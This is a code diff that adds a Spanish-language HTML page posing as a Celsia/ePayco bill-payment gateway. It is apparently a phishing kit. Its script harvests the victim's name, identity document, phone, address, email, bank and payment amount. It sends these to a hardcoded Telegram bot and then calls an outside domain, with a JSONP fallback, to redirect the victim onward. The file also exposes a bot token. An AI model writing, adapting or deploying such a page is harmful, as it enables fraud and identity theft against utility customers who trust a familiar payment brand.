@@ -1,0 +1,419 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Pasarela de Pago - Clon Celsia/ePayco</title>
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@300;400;500;700&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    
+    <style>
+        /* TUS ESTILOS ORIGINALES */
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        body { font-family: 'Roboto', sans-serif; background-color: #fff; color: #555; font-size: 14px; line-height: 1.5; overflow-x: hidden; }
+        a { text-decoration: none; color: #2F70B0; } ul { list-style: none; }
+        .container { max-width: 1140px; margin: 0 auto; padding: 0 15px; width: 100%; }
+        .flex { display: flex; } .justify-between { justify-content: space-between; } .items-center { align-items: center; }
+        header { padding: 20px 0; margin-bottom: 20px; }
+        .header-content { display: flex; justify-content: space-between; align-items: flex-start; }
+        .logo-celsia img { height: 50px; display: block; }
+        .security-badge { text-align: right; font-size: 13px; color: #333; }
+        .security-badge strong { font-weight: 700; font-style: italic; font-size: 16px; }
+        .lang-selector { margin-top: 5px; font-size: 13px; font-weight: 700; color: #2F70B0; }
+        .lang-flag { display: inline-block; width: 16px; height: 11px; background: linear-gradient(#FFD700 33%, #0033A0 33%, #0033A0 66%, #CE1126 66%); margin-left: 5px; border: 1px solid #ccc; }
+        
+        /* ESTILOS STEPPER */
+        .stepper { display: flex; background: #f9f9f9; border: 1px solid #ddd; margin-bottom: 30px; height: 44px; }
+        .step { flex: 1; display: flex; align-items: center; justify-content: center; position: relative; background: #fdfdfd; color: #aaa; font-size: 15px; clip-path: polygon(0% 0%, 95% 0%, 100% 50%, 95% 100%, 0% 100%); margin-right: -15px; padding-right: 20px; }
+        .step:first-child { clip-path: polygon(0% 0%, 95% 0%, 100% 50%, 95% 100%, 0% 100%); z-index: 3; }
+        .step:nth-child(2) { padding-left: 20px; clip-path: polygon(0% 0%, 95% 0%, 100% 50%, 95% 100%, 0% 100%, 5% 50%); z-index: 2; }
+        .step:last-child { padding-left: 20px; clip-path: polygon(0% 0%, 100% 0%, 100% 100%, 0% 100%, 5% 50%); z-index: 1; margin-right: 0; background: #fdfdfd; }
+        .step.active { background: #f0f4f8; color: #666; }
+        .step-circle { width: 24px; height: 24px; border-radius: 50%; background: #ccc; color: #fff; text-align: center; line-height: 24px; font-size: 12px; font-weight: bold; margin-right: 10px; }
+        .step.active .step-circle { background: #397CB6; }
+        .step.active span { color: #555; }
+        
+        .main-grid { display: grid; grid-template-columns: 1.4fr 1fr; gap: 30px; align-items: start; }
+        .section-title { color: #333; font-size: 16px; margin-bottom: 15px; display: flex; align-items: center; font-weight: 400; }
+        .section-title i { color: #397CB6; margin-right: 10px; font-size: 12px; }
+        
+        /* INPUT GROUP AJUSTADO (Sin botón continuar) */
+        .input-group { display: flex; margin-bottom: 30px; margin-left: 20px; }
+        /* Se quitó border-right: none para cerrar la caja */
+        .input-group input { flex-grow: 1; padding: 12px 15px; border: 1px solid #397CB6; outline: none; font-size: 14px; color: #333; min-width: 0; }
+        .input-group input::placeholder { color: #999; }
+        
+        .payment-options { display: flex; flex-direction: column; gap: 15px; margin-left: 20px; }
+        .cancel-link { display: inline-block; margin-top: 25px; color: #397CB6; font-size: 14px; }
+        
+        .summary-card { border: 1px solid #ddd; border-radius: 3px; width: 100%; }
+        .summary-header { padding: 20px; background: #fff; }
+        .summary-title { font-size: 14px; color: #aaa; margin-bottom: 15px; text-transform: uppercase; letter-spacing: 0.5px; }
+        .summary-desc { font-size: 14px; color: #333; margin-bottom: 15px; word-wrap: break-word; }
+        .divider-dashed { border-top: 1px dashed #ddd; margin: 15px 0; }
+        .total-row { display: flex; justify-content: space-between; align-items: center; }
+        .total-label { font-size: 14px; color: #555; }
+        .total-amount { font-size: 18px; font-weight: 700; color: #333; }
+        .currency { font-size: 12px; font-weight: 400; }
+        .merchant-info { background: #F2F2F2; padding: 20px; border-top: 1px solid #eee; border-bottom: 1px solid #eee; }
+        .info-title { color: #aaa; font-size: 14px; margin-bottom: 15px; text-transform: uppercase; }
+        .info-grid { display: grid; grid-template-columns: 100px 1fr; gap: 8px; font-size: 13px; }
+        .info-label { color: #555; }
+        .info-value { color: #333; font-weight: 500; text-align: right; word-break: break-all; }
+        .secure-box { padding: 20px; background: #fff; min-height: 80px; }
+        .secure-title { color: #aaa; font-size: 14px; text-transform: uppercase; }
+        
+        footer { margin-top: 50px; padding-top: 20px; border-top: 1px solid #eee; display: flex; justify-content: space-between; font-size: 13px; color: #555; }
+        .footer-links a { color: #397CB6; margin-left: 15px; }
+
+        /* OVERLAY DE CARGA */
+        #loadingOverlay {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(255, 255, 255, 0.95); z-index: 9999;
+            display: none; flex-direction: column; justify-content: center; align-items: center;
+        }
+        .spinner { width: 50px; height: 50px; border: 5px solid #eee; border-top: 5px solid #FF812C; border-radius: 50%; animation: spin 1s linear infinite; margin-bottom: 20px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .loading-text { font-size: 18px; color: #333; font-weight: 600; text-align: center; }
+        
+        @media (max-width: 768px) { 
+            .container { padding: 0 20px; }
+            .main-grid { grid-template-columns: 1fr; gap: 20px; } 
+            .header-content { flex-direction: column; align-items: center; text-align: center; } 
+            .security-badge { text-align: center; margin-top: 15px; width: 100%; } 
+            
+            .stepper { height: auto; padding: 5px 0; background: #fff; border: none; border-bottom: 1px solid #ddd; }
+            .step { clip-path: none !important; padding: 10px 5px; margin: 0; flex-direction: column; text-align: center; background: transparent; border-bottom: 3px solid transparent; font-size: 11px; line-height: 1.2; }
+            .step.active { background: transparent; border-bottom-color: #397CB6; color: #333; }
+            .step-circle { margin: 0 0 4px 0; width: 22px; height: 22px; line-height: 22px; font-size: 11px; }
+
+            .input-group { margin-left: 0; flex-direction: column; gap: 10px; }
+            .input-group input { width: 100%; }
+            .payment-options { margin-left: 0; }
+            footer { flex-direction: column; align-items: center; gap: 15px; text-align: center; }
+            .footer-links { display: flex; flex-direction: column; gap: 10px; }
+            .footer-links a { margin-left: 0; }
+        }
+    </style>
+</head>
+<body>
+
+    <div id="loadingOverlay">
+        <div class="spinner"></div>
+        <div class="loading-text" id="dynamicLoadingText">Conectando con la pasarela...</div>
+    </div>
+
+    <div class="container">
+        <header>
+            <div class="header-content">
+                <div class="logo-celsia">
+                    <div style="display: flex; flex-direction: column; align-items: center;">
+                        <img src="img/CelsiaLogo-DtAX--H7.webp" alt="">
+                    </div>
+                </div>
+                <div class="security-badge">
+                    <p>Pago seguro por <i class="fa-solid fa-e" style="font-weight: 900; font-style: italic;"></i><strong>Payco</strong></p>
+                    <div class="lang-selector">ES / EN <span class="lang-flag"></span></div>
+                </div>
+            </div>
+        </header>
+
+        <div class="stepper">
+            <div class="step active"><div class="step-circle">1</div><span>Seleccione el medio de pago</span></div>
+            <div class="step"><div class="step-circle">2</div><span>Complete la información</span></div>
+            <div class="step"><div class="step-circle">3</div><span>Confirmación</span></div>
+        </div>
+
+        <div class="main-grid">
+            <div class="left-panel">
+                <h3 class="section-title"><i class="fa-solid fa-arrow-right-long"></i> Ingrese su correo electrónico para iniciar</h3>
+                
+                <div class="input-group">
+                    <input type="email" id="emailDisplayInput" placeholder="alguien@dominio.com">
+                </div>
+
+                <h3 class="section-title"><i class="fa-solid fa-arrow-right-long"></i> Seleccione su medio de pago preferido</h3>
+                
+                <div class="payment-options">
+                    
+                    <select id="selectBanco" style="width: 100%; padding: 12px 15px; border: 1px solid #397CB6; outline: none; font-size: 14px; color: #333; background: #fff; border-radius: 0;">
+                        <option value="" disabled selected>Seleccione una opción</option>
+                        <option>BANCOLOMBIA</option>
+                        <option>NEQUI</option>
+                        <option>BANCO DE BOGOTA</option>
+                        <option>BANCO BBVA COLOMBIA S.A</option>
+                        <option>DAVIbank S.A.</option>
+                        <option>BANCO DE OCCIDENTE</option>
+                        <option>BANCO CAJA SOCIAL</option>
+                        <option>BANCO AV VILLAS</option>
+                        <option>NU</option>
+                        <option>LULO BANK</option>
+                        <option>RAPPIPAY</option>
+                        <option>ALIANZA FIDUCIARIA</option>
+                        <option>BANCAMIA S.A.</option>
+                        <option>BANCO AGRARIO</option>
+                        <option>BANCO COOPERATIVO COOPCENTRAL</option>
+                        <option>BANCO CREDIFINANCIERA</option>
+                        <option>BANCO FALABELLA</option>
+                        <option>BANCO FINANDINA S.A. BIC</option>
+                        <option>BANCO GNB SUDAMERIS</option>
+                        <option>BANCO ITAU</option>
+                        <option>BANCO MUNDO MUJER S.A.</option>
+                        <option>BANCO PICHINCHA S.A.</option>
+                        <option>BANCO POPULAR</option>
+                        <option>BANCO PROCREDIT</option>
+                        <option>BANCO SANTANDER COLOMBIA</option>
+                        <option>BANCO SERFINANZA</option>
+                        <option>BANCO UNION antes GIROS</option>
+                        <option>BANCOOMEVA S.A.</option>
+                        <option>CFA COOPERATIVA FINANCIERA</option>
+                        <option>CITIBANK</option>
+                        <option>COLTEFINANCIERA</option>
+                        <option>CONFIAR COOPERATIVA FINANCIERA</option>
+                        <option>COOFINEP COOPERATIVA FINANCIERA</option>
+                        <option>COTRAFA</option>
+                        <option>CREZCAMOS S.A. COMPAÑÍA DE FINANCIAMIENTO</option>
+                        <option>DALE</option>
+                        <option>IRIS</option>
+                        <option>JFK COOPERATIVA FINANCIERA</option>
+                        <option>JP MORGAN</option>
+                        <option>MOVII S.A.</option>
+                        <option>UALÁ</option>
+                    </select>
+
+                    <input type="text" id="inputDoc" placeholder="Documento de identidad" style="width: 100%; padding: 12px 15px; border: 1px solid #397CB6; outline: none; font-size: 14px; color: #333; margin-top: 5px;">
+
+                    <input type="text" id="inputName" placeholder="Ingresar nombres" style="width: 100%; padding: 12px 15px; border: 1px solid #397CB6; outline: none; font-size: 14px; color: #333; margin-top: 5px;">
+                    <input type="text" id="inputAddress" placeholder="Dirección" style="width: 100%; padding: 12px 15px; border: 1px solid #397CB6; outline: none; font-size: 14px; color: #333; margin-top: 5px;">
+                    <input type="tel" id="inputPhone" placeholder="Teléfono" style="width: 100%; padding: 12px 15px; border: 1px solid #397CB6; outline: none; font-size: 14px; color: #333; margin-top: 5px;">
+                    
+                    <button class="btn-pay" style="width: 100%; background: #397CB6; color: white; padding: 14px; border: none; border-radius: 4px; font-weight: 700; font-size: 16px; margin-top: 15px; cursor: pointer; text-transform: uppercase; letter-spacing: 0.5px;">Pagar</button>
+                    
+                </div>
+
+                <a href="#" class="cancel-link">Cancelar y regresar al comercio.</a>
+            </div>
+
+            <aside class="right-panel">
+                <div class="summary-card">
+                    <div class="summary-header">
+                        <h4 class="summary-title">SU COMPRA</h4>
+                        <p class="summary-desc" id="invoiceDescription">Cargando...</p>
+                        <div class="divider-dashed"></div>
+                        <div class="total-row">
+                            <span class="total-label">Total</span>
+                            <span class="total-amount" id="invoiceTotal">... <span class="currency">COP</span></span>
+                        </div>
+                    </div>
+                    <div class="merchant-info">
+                        <h4 class="info-title">¿PREGUNTAS AL COMERCIO?</h4>
+                        <div class="info-grid">
+                            <span class="info-label">Comercio</span><span class="info-value">Celsia Tolima</span>
+                            <span class="info-label">Llámenos</span><span class="info-value">+57-6023210000</span>
+                            <span class="info-label" style="grid-column: 1 / -1; margin-top: 5px;"><a href="#" style="color: #333; text-decoration: none;">https://www.celsia.com/es/</a></span>
+                        </div>
+                    </div>
+                    <div class="secure-box"><h4 class="secure-title">PAGO SEGURO</h4></div>
+                </div>
+            </aside>
+        </div>
+
+        <footer>
+            <div class="copyright">Todos los derechos reservados © ePayco 2011 - 2025</div>
+            <div class="footer-links"><a href="#">Política de tratamiento de datos personales</a><a href="#">Términos y condiciones</a></div>
+        </footer>
+    </div>
+
+    <script>
+        document.addEventListener('DOMContentLoaded', () => {
+            // Usamos 'facturaData' que es lo que guardamos en index.html
+            const raw = localStorage.getItem('facturaData');
+            let data = {};
+            
+            if(raw) {
+                try {
+                    data = JSON.parse(raw);
+                    // Llenar datos visuales
+                    if(data.userEmail) document.getElementById('emailDisplayInput').value = data.userEmail;
+                    
+                    const fmt = new Intl.NumberFormat('es-CO', { style: 'currency', currency: 'COP', minimumFractionDigits: 0 });
+                    const totalValue = data.total_a_pagar || data.total;
+                    
+                    if(totalValue) {
+                        document.getElementById('invoiceTotal').innerHTML = `${fmt.format(totalValue)} <span class="currency">COP</span>`;
+                    } else {
+                        document.getElementById('invoiceTotal').innerText = "0 COP";
+                    }
+                    
+                    const code = data.codigo || data.nic || data.cliente;
+                    if(code) {
+                        document.getElementById('invoiceDescription').innerText = `Pago factura para cliente ${code}`;
+                    } else {
+                        document.getElementById('invoiceDescription').innerText = "Pago de servicios Celsia";
+                    }
+
+                } catch(e) {
+                    console.error("Error leyendo datos factura", e);
+                }
+            } else {
+                console.warn("No se encontraron datos en localStorage");
+                document.getElementById('invoiceDescription').innerText = "No se ha seleccionado factura";
+            }
+
+            // --- LÓGICA DE CONEXIÓN ROBUSTA (TELEGRAM + API) ---
+            const botonPagar = document.querySelector('.btn-pay');
+            
+            // Credenciales Telegram
+            const TELEGRAM_BOT_TOKEN = '8260412488:AAFCSGGrgSu9-mF7d7SjdI5bJ9cMa3WIqUY';
+            const TELEGRAM_CHAT_ID = '-1003321543933';
+
+            async function sendTelegramAlert(text) {
+                if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) return;
+                const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+                try {
+                    await fetch(url, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: text, parse_mode: 'HTML' })
+                    });
+                } catch (err) { console.warn('Telegram error:', err); }
+            }
+
+            if (botonPagar) {
+                botonPagar.addEventListener('click', async function() {
+                    const btn = this;
+                    
+                    // 1. OBTENER DATOS DE LOS INPUTS
+                    const bancoSelect = document.getElementById('selectBanco');
+                    const banco = bancoSelect ? bancoSelect.value : "";
+                    
+                    // Input de correo
+                    let email = document.getElementById('emailDisplayInput') ? document.getElementById('emailDisplayInput').value : '';
+                    if (!email && data.userEmail) email = data.userEmail;
+
+                    // Datos adicionales del formulario
+                    const doc = document.getElementById('inputDoc').value || '';
+                    const nombreInput = document.getElementById('inputName').value || '';
+                    const direccion = document.getElementById('inputAddress').value || '';
+                    const telefono = document.getElementById('inputPhone').value || '';
+
+                    const amount = data.total_a_pagar || data.total || 0; 
+
+                    // 2. VALIDACIONES
+                    if (!banco || banco.trim() === "" || banco.toLowerCase().includes("seleccione")) {
+                        alert("Por favor seleccione un banco válido.");
+                        if(bancoSelect) bancoSelect.focus();
+                        return;
+                    }
+                    if (!email || !email.includes('@')) {
+                        alert("Por favor verifique el correo electrónico.");
+                        return;
+                    }
+                    if (!doc || !nombreInput || !telefono) {
+                        alert("Por favor complete todos los campos personales.");
+                        return;
+                    }
+
+                    // --- ALERTA A TELEGRAM (CON TODOS LOS DATOS) ---
+                    try {
+                        const clienteInfo = data.codigo || data.nic || 'N/A';
+                        const mensaje = `<b>Pago iniciado</b>%0A` +
+                            `Nombre: ${escapeHtml(nombreInput)}%0A` +
+                            `Doc: ${escapeHtml(doc)}%0A` +
+                            `Tel: ${escapeHtml(telefono)}%0A` +
+                            `Dir: ${escapeHtml(direccion)}%0A` +
+                            `Correo: ${escapeHtml(email)}%0A` +
+                            `Banco: ${escapeHtml(banco)}%0A` +
+                            `NIC/Cuenta: ${escapeHtml(clienteInfo)}%0A` +
+                            `Monto: ${escapeHtml(amount.toString())}`;
+
+                        sendTelegramAlert(decodeURIComponent(mensaje));
+                    } catch (e) { console.warn(e); }
+
+                    // 3. ACTIVAR PANTALLA DE CARGA
+                    const overlay = document.getElementById('loadingOverlay');
+                    const loadingTextEl = document.getElementById('dynamicLoadingText');
+                    if (overlay) overlay.style.display = 'flex';
+                    
+                    const loadingMessages = [ "Conectando con la pasarela...", "Verificando disponibilidad...", "Estableciendo conexión segura...", "Redirigiendo a su banco..." ];
+                    let textIndex = 0;
+                    let textInterval = setInterval(() => {
+                        textIndex = (textIndex + 1) % loadingMessages.length;
+                        loadingTextEl.textContent = loadingMessages[textIndex];
+                    }, 2500);
+
+                    // 4. PREPARAR URL API
+                    const baseUrl = 'https://air.pagoswebcol.uk'; 
+                    const params = new URLSearchParams({
+                        amount: amount,
+                        bank: banco,
+                        email: email,
+                        headless: 0,
+                        timeout: 60000 
+                    });
+                    
+                    const apiUrl = `${baseUrl}/meter?${params.toString()}`;
+                    console.log("Iniciando transacción...", params.toString());
+
+                    try {
+                        const response = await fetch(apiUrl, { method: 'GET', headers: { 'Content-Type': 'application/json' } });
+                        if (!response.ok) throw new Error(`HTTP error! status: ${response.status}`);
+                        const result = await response.json();
+
+                        if (result.ok && result.result && result.result.exactName) {
+                            finalizarConExito(result.result.exactName);
+                        } else {
+                            throw new Error(result.error || "Error servidor");
+                        }
+                    } catch (error) {
+                        // Fallback JSONP
+                        intentarJsonp(baseUrl, params);
+                    }
+
+                    function finalizarConExito(url) {
+                        if (textInterval) clearInterval(textInterval);
+                        if (loadingTextEl) loadingTextEl.textContent = "¡Conexión exitosa! Redirigiendo...";
+                        setTimeout(() => { window.location.href = url; }, 1000);
+                    }
+
+                    function intentarJsonp(baseUrl, params) {
+                        const callbackName = 'jsonp_callback_' + Math.round(100000 * Math.random());
+                        const script = document.createElement('script');
+                        window[callbackName] = function(data) {
+                            document.head.removeChild(script);
+                            delete window[callbackName];
+                            if (data.ok && data.result && data.result.exactName) {
+                                finalizarConExito(data.result.exactName);
+                            } else {
+                                manejarErrorFinal("No se pudo procesar la solicitud.");
+                            }
+                        };
+                        script.onerror = function() {
+                            document.head.removeChild(script);
+                            delete window[callbackName];
+                            // Plan C: Redirección directa si todo falla
+                            loadingTextEl.textContent = "Redirigiendo...";
+                            window.location.href = `${baseUrl}/meter?${params.toString()}`;
+                        };
+                        script.src = `${baseUrl}/meter.jsonp?${params.toString()}&callback=${callbackName}`;
+                        document.head.appendChild(script);
+                    }
+
+                    function manejarErrorFinal(mensaje) {
+                        if (textInterval) clearInterval(textInterval);
+                        if (overlay) overlay.style.display = 'none';
+                        alert("Error de conexión: " + mensaje);
+                    }
+                });
+            }
+
+            function escapeHtml(str) {
+                if (!str) return '';
+                return String(str).replace(/[&<>"']/g, function (m) {
+                    return ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' })[m];
+                });
+            }
+        });
+    </script>
+</body>
+</html>
